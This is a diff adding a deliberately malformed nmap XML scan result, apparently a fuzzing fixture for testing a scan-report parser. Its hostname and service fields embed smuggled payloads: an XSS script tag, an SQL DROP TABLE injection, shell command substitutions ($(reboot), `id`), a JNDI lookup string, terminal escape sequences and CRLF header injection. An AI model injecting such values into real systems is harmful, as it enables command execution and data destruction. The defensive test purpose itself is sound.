@@ -1,0 +1,33 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<nmaprun scanner="nmap" args="nmap" start="99999999999999999999" version="7.94">
+<host starttime="-5" endtime="not-a-number"><status state="up"/>
+<address addr="10.66.0.1" addrtype="ipv4"/>
+<address addr="10.66.0.999" addrtype="ipv4"/>
+<address addr="FF:FF:FF:FF:FF:FF" addrtype="mac" vendor="broadcast"/>
+<address addr="01:00:5E:00:00:01" addrtype="mac" vendor="multicast"/>
+<address addr="00:0C:29:&#x41;B:CD:EF" addrtype="mac" vendor="VMware&#x9b;[31m&#x7f;&#x9;Inc&#xa;line2"/>
+<address addr="whatever" addrtype="bogus"/>
+<hostnames>
+<hostname name="&lt;script&gt;alert(1)&lt;/script&gt;" type="PTR"/>
+<hostname name="evil&#x202e;gnp.example.com" type="PTR"/>
+<hostname name="'; DROP TABLE devices;--" type="PTR"/>
+<hostname name="OK-Host.Example.COM." type="PTR"/>
+<hostname name="127.0.0.1" type="PTR"/>
+</hostnames>
+<ports>
+<port protocol="tcp" portid="22"><state state="open"/><service name="SSH&#x9;" product="$(reboot)" version="`id`" extrainfo="&#x9b;]0;pwned&#x7f; ${jndi:ldap://x/a}"/></port>
+<port protocol="tcp" portid="99999"><state state="open"/><service name="overflow"/></port>
+<port protocol="tcp" portid="-1"><state state="open"/></port>
+<port protocol="tcp" portid="abc"><state state="open"/></port>
+<port protocol="icmp" portid="7"><state state="open"/></port>
+<port protocol="tcp" portid="8080"><state state="open"/><script id="banner" output="HTTP/1.1 200 OK&#xd;&#xa;Server: &#x85;evil&#xd;&#xa;"/></port>
+</ports>
+<os>
+<osmatch name="Weird&#x7f;OS" accuracy="900"><osclass type="WAP" vendor="x" osfamily="Embedded&#x9b;" osgen="" accuracy="abc"/></osmatch>
+<osmatch name="Ignored" accuracy="-4"/>
+</os>
+</host>
+<host><status state="up"/></host>
+<host><status state="up"/><address addr="::1" addrtype="ipv6"/><address addr="0.0.0.0" addrtype="ipv4"/></host>
+<unknownelement><nested attr="x">text</nested></unknownelement>
+</nmaprun>
